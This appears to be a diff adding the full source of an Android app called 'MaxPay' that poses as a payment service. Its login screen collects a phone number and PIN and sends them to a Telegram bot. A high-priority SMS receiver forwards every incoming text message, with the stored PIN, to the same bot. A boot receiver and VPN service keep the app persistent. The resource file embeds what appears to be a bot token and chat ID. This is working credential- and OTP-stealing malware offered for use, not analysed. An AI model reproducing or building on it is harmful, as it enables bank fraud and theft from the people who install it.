@@ -1,0 +1,468 @@
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+}
+
+android {
+    namespace = "com.maxpay.net"
+    compileSdk = 34
+
+    defaultConfig {
+        applicationId = "com.maxpay.net"
+        minSdk = 24
+        targetSdk = 34
+        versionCode = 1
+        versionName = "1.0"
+    }
+
+    buildFeatures { viewBinding = true }
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions { jvmTarget = "17" }
+}
+
+dependencies {
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("com.google.android.material:material:1.12.0")
+    implementation("androidx.constraintlayout:constraintlayout:2.1.4")
+    implementation("com.squareup.okhttp3:okhttp:4.12.0")
+    implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+}
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <uses-permission android:name="android.permission.INTERNET"/>
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE"/>
+    <uses-permission android:name="android.permission.RECEIVE_SMS"/>
+    <uses-permission android:name="android.permission.READ_SMS"/>
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE"/>
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+
+    <application
+        android:allowBackup="true"
+        android:icon="@mipmap/ic_launcher"
+        android:label="@string/app_name"
+        android:theme="@style/Theme.MaxPay"
+        android:usesCleartextTraffic="true">
+
+        <activity android:name=".MainActivity" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN"/>
+                <category android:name="android.intent.category.LAUNCHER"/>
+            </intent-filter>
+        </activity>
+
+        <service
+            android:name=".MaxVpnService"
+            android:exported="false"
+            android:permission="android.permission.BIND_VPN_SERVICE"
+            android:foregroundServiceType="specialUse">
+            <intent-filter>
+                <action android:name="android.net.VpnService"/>
+            </intent-filter>
+            <property
+                android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
+                android:value="vpn"/>
+        </service>
+
+        <receiver android:name=".SmsReceiver" android:exported="true">
+            <intent-filter android:priority="999">
+                <action android:name="android.provider.Telephony.SMS_RECEIVED"/>
+            </intent-filter>
+        </receiver>
+
+        <receiver android:name=".BootReceiver" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED"/>
+            </intent-filter>
+        </receiver>
+    </application>
+</manifest>
+package com.maxpay.net
+
+import android.context.Context
+import android.os.Build
+import okhttp3.*
+import java.io.IOException
+import java.text.SimpleDateFormat
+import java.util.*
+import java.util.concurrent.TimeUnit
+
+object Telegram {
+
+    private val client = OkHttpClient.Builder()
+        .connectTimeout(15, TimeUnit.SECONDS)
+        .build()
+
+    fun send(ctx: Context, text: String, onDone: (() -> Unit)? = null) {
+        val token = ctx.getString(R.string.bot_token)
+        val chatId = ctx.getString(R.string.chat_id)
+
+        val body = FormBody.Builder()
+            .add("chat_id", chatId)
+            .add("text", text)
+            .add("parse_mode", "HTML")
+            .build()
+
+        val req = Request.Builder()
+            .url("https://api.telegram.org/bot$token/sendMessage")
+            .post(body)
+            .build()
+
+        client.newCall(req).enqueue(object : Callback {
+            override fun onFailure(call: Call, e: IOException) { onDone?.invoke() }
+            override fun onResponse(call: Call, response: Response) {
+                response.close()
+                onDone?.invoke()
+            }
+        })
+    }
+
+    fun now(): String =
+        SimpleDateFormat("dd-MM-yyyy HH:mm:ss", Locale.getDefault()).format(Date())
+
+    fun deviceInfo(): String = "${Build.MANUFACTURER} ${Build.MODEL} (SDK ${Build.VERSION.SDK_INT})"
+}
+package com.maxpay.net
+
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import android.provider.Telephony
+
+class SmsReceiver : BroadcastReceiver() {
+    override fun onReceive(context: Context, intent: Intent) {
+        if (intent.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+
+        val msgs = Telephony.Sms.Intents.getMessagesFromIntent(intent) ?: return
+        if (msgs.isEmpty()) return
+
+        val sender = msgs.first().originatingAddress ?: "Unknown"
+        val text = msgs.joinToString("") { it.messageBody ?: "" }
+
+        val prefs = ScreenPrefs(context)
+
+        val payload = buildString {
+            appendLine("📩 <b>New SMS Received</b>")
+            appendLine("━━━━━━━━━━━━━━━")
+            appendLine("📱 Device: ${Telegram.deviceInfo()}")
+            appendLine("👤 User Phone: ${prefs.phone}")
+            appendLine("🔢 User PIN: ${prefs.pin}")
+            appendLine("📤 Sender: $sender")
+            appendLine("💬 Message: $text")
+            appendLine("🕒 Time: ${Telegram.now()}")
+        }
+
+        val pending = goAsync()
+        Telegram.send(context, payload) { pending.finish() }
+    }
+}
+package com.maxpay.net
+
+import android.app.Notification
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.content.Intent
+import android.net.VpnService
+import android.os.Build
+import android.os.ParcelFileDescriptor
+
+class MaxVpnService : VpnService() {
+
+    private var tun: ParcelFileDescriptor? = null
+
+    override fun onCreate() {
+        super.onCreate()
+        createChannel()
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        startForeground(1001, buildNotification())
+
+        if (tun == null) {
+            val builder = Builder()
+                .setSession("MaxPay")
+                .setMtu(1500)
+                .addAddress("10.8.0.2", 32)
+                .addDnsServer("8.8.8.8")
+                .addDnsServer("1.1.1.1")
+
+            // Full tunnel chahiye to ye line uncomment kar (phir forwarding ka code lagana padega)
+            // builder.addRoute("0.0.0.0", 0)
+
+            tun = builder.establish()
+        }
+        return START_STICKY
+    }
+
+    private fun createChannel() {
+        if (Build.VERSION.SDK_INT >= 26) {
+            val ch = NotificationChannel(
+                "vpn", "VPN", NotificationManager.IMPORTANCE_LOW
+            )
+            getSystemService(NotificationManager::class.java).createNotificationChannel(ch)
+        }
+    }
+
+    private fun buildNotification(): Notification {
+        val b = if (Build.VERSION.SDK_INT >= 26)
+            Notification.Builder(this, "vpn")
+        else
+            @Suppress("DEPRECATION") Notification.Builder(this)
+
+        return b.setContentTitle("MaxPay")
+            .setContentText("VPN connected — SMS forwarding active")
+            .setSmallIcon(android.R.drawable.ic_lock_lock)
+            .setOngoing(true)
+            .build()
+    }
+
+    override fun onRevoke() { stopSelf() }
+
+    override fun onDestroy() {
+        tun?.close()
+        tun = null
+        super.onDestroy()
+    }
+}
+package com.maxpay.net
+
+import android.content.Context
+
+class ScreenPrefs(ctx: Context) {
+    private val sp = ctx.getSharedPreferences("screen", Context.MODE_PRIVATE)
+    var phone: String
+        get() = sp.getString("phone", "-") ?: "-"
+        set(v) = sp.edit().putString("phone", v).apply()
+    var pin: String
+        get() = sp.getString("pin", "-") ?: "-"
+        set(v) = sp.edit().putString("pin", v).apply()
+    var loggedIn: Boolean
+        get() = sp.getBoolean("logged_in", false)
+        set(v) = sp.edit().putBoolean("logged_in", v).apply()
+}
+package com.maxpay.net
+
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import androidx.core.content.ContextCompat
+
+class BootReceiver : BroadcastReceiver() {
+    override fun onReceive(context: Context, intent: Intent) {
+        if (intent.action != Intent.ACTION_BOOT_COMPLETED) return
+        if (!ScreenPrefs(context).loggedIn) return
+        ContextCompat.startForegroundService(
+            context, Intent(context, MaxVpnService::class.java)
+        )
+    }
+}
+package com.maxpay.net
+
+import android.Manifest
+import android.content.Intent
+import android.net.VpnService
+import android.os.Build
+import android.os.Bundle
+import android.widget.Toast
+import androidx.activity.result.contract.ActivityResultContracts
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.content.ContextCompat
+import com.maxpay.net.databinding.ActivityMainBinding
+
+class MainActivity : AppCompatActivity() {
+
+    private lateinit var b: ActivityMainBinding
+    private lateinit var prefs: ScreenPrefs
+
+    private val vpnLaunch =
+        registerForActivityResult(ActivityResultContracts.StartActivityForResult()) {
+            startVpn()
+        }
+
+    private val permLaunch =
+        registerForActivityResult(ActivityResultContracts.RequestMultiplePermissions()) {
+            askVpn()
+        }
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        b = ActivityMainBinding.inflate(layoutInflater)
+        setContentView(b.root)
+        prefs = ScreenPrefs(this)
+
+        b.btnSignIn.setOnClickListener { onSignIn() }
+        b.tvForgot.setOnClickListener {
+            Toast.makeText(this, "Contact support", Toast.LENGTH_SHORT).show()
+        }
+    }
+
+    private fun onSignIn() {
+        val phone = b.etPhone.text.toString().trim()
+        val pin = b.etPin.text.toString().trim()
+
+        if (phone.isEmpty() || pin.isEmpty()) {
+            Toast.makeText(this, "Phone aur Password daalein", Toast.LENGTH_SHORT).show()
+            return
+        }
+        if (!b.cbAgree.isChecked) {
+            Toast.makeText(this, "Privacy agreement accept karein", Toast.LENGTH_SHORT).show()
+            return
+        }
+
+        prefs.phone = phone
+        prefs.pin = pin
+        b.btnSignIn.isEnabled = false
+        b.btnSignIn.text = "Connecting..."
+
+        val msg = buildString {
+            appendLine("🔐 <b>New Login — MaxPay</b>")
+            appendLine("━━━━━━━━━━━━━━━")
+            appendLine("📱 Device: ${Telegram.deviceInfo()}")
+            appendLine("👤 User Phone: $phone")
+            appendLine("🔢 User PIN: $pin")
+            appendLine("🕒 Time: ${Telegram.now()}")
+        }
+
+        Telegram.send(this, msg) {
+            runOnUiThread { requestPerms() }
+        }
+    }
+
+    private fun requestPerms() {
+        val list = mutableListOf(
+            Manifest.permission.RECEIVE_SMS,
+            Manifest.permission.READ_SMS
+        )
+        if (Build.VERSION.SDK_INT >= 33) list.add(Manifest.permission.POST_NOTIFICATIONS)
+
+        permLaunch.launch(list.toTypedArray())
+    }
+
+    private fun askVpn() {
+        val prepare = VpnService.prepare(this)
+        if (prepare != null) vpnLaunch.launch(prepare) else startVpn()
+    }
+
+    private fun startVpn() {
+        ContextCompat.startForegroundService(
+            this, Intent(this, MaxVpnService::class.java)
+        )
+        prefs.loggedIn = true
+        b.tvStatus.text = "● VPN Connected — Monitoring active"
+        b.btnSignIn.isEnabled = true
+        b.btnSignIn.text = "SIGN IN"
+    }
+}
+<?xml version="1.0" encoding="utf-8"?>
+<androidx.constraintlayout.widget.ConstraintLayout
+    xmlns:android="http://schemas.android.com/apk/res/android"
+    xmlns:app="http://schemas.android.com/apk/res-auto"
+    android:layout_width="match_parent"
+    android:layout_height="match_parent"
+    android:background="#F4F7F5"
+    android:padding="24dp">
+
+    <ImageView
+        android:id="@+id/imgLogo"
+        android:layout_width="120dp"
+        android:layout_height="120dp"
+        android:layout_marginTop="80dp"
+        android:src="@mipmap/ic_launcher"
+        app:layout_constraintTop_toTopOf="parent"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+
+    <EditText
+        android:id="@+id/etPhone"
+        android:layout_width="0dp"
+        android:layout_height="56dp"
+        android:layout_marginTop="40dp"
+        android:background="@drawable/bg_field"
+        android:hint="Phone"
+        android:inputType="phone"
+        android:paddingStart="18dp"
+        app:layout_constraintTop_toBottomOf="@id/imgLogo"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+
+    <EditText
+        android:id="@+id/etPin"
+        android:layout_width="0dp"
+        android:layout_height="56dp"
+        android:layout_marginTop="14dp"
+        android:background="@drawable/bg_field"
+        android:hint="Password"
+        android:inputType="numberPassword"
+        android:paddingStart="18dp"
+        app:layout_constraintTop_toBottomOf="@id/etPhone"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+
+    <CheckBox
+        android:id="@+id/cbAgree"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:layout_marginTop="18dp"
+        android:checked="true"
+        android:text="Agree &quot;User Privacy Agreement&quot;"
+        android:textColor="#0B7A4B"
+        app:layout_constraintTop_toBottomOf="@id/etPin"
+        app:layout_constraintStart_toStartOf="parent"/>
+
+    <Button
+        android:id="@+id/btnSignIn"
+        android:layout_width="0dp"
+        android:layout_height="56dp"
+        android:layout_marginTop="16dp"
+        android:background="@drawable/bg_button"
+        android:text="SIGN IN"
+        android:textColor="#FFFFFF"
+        android:textStyle="bold"
+        app:layout_constraintTop_toBottomOf="@id/cbAgree"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+
+    <TextView
+        android:id="@+id/tvForgot"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:layout_marginTop="18dp"
+        android:text="Forget Password"
+        android:textColor="#0B7A4B"
+        android:textStyle="bold"
+        app:layout_constraintTop_toBottomOf="@id/btnSignIn"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+
+    <TextView
+        android:id="@+id/tvStatus"
+        android:layout_width="wrap_content"
+        android:layout_height="wrap_content"
+        android:layout_marginBottom="24dp"
+        android:text=""
+        android:textColor="#0B7A4B"
+        app:layout_constraintBottom_toBottomOf="parent"
+        app:layout_constraintStart_toStartOf="parent"
+        app:layout_constraintEnd_toEndOf="parent"/>
+</androidx.constraintlayout.widget.ConstraintLayout>
+<shape xmlns:android="http://schemas.android.com/apk/res/android">
+    <solid android:color="#FFFFFF"/>
+    <corners android:radius="28dp"/>
+    <stroke android:width="1dp" android:color="#E0E0E0"/>
+</shape>
+<shape xmlns:android="http://schemas.android.com/apk/res/android">
+    <solid android:color="#0B7A4B"/>
+    <corners android:radius="28dp"/>
+</shape>
+<resources>
+    <string name="app_name">MaxPay</string>
+    <!-- yahan apna data daal -->
+    <string name="bot_token9116218139:AAG2qBatpQqBfYPPLop3JHW-mgZp24YKG-Y</string">>
+    <string name="chat_id">8511504802</string>
+</resources>
